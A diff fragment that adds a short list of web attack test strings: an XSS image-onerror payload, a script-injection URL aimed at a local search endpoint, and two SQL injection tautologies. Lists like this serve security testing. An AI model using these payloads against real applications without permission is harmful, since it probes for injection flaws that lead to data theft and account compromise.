@@ -1,0 +1,13 @@
+
+        
+      
+        
+        
+<img src=x onerror=alert('XSS')>
+http://127.0.0.1:5000/search?q=<script>alert(1)</script>
+
+
+' OR '1'='1
+' OR 1=1 --
+
+
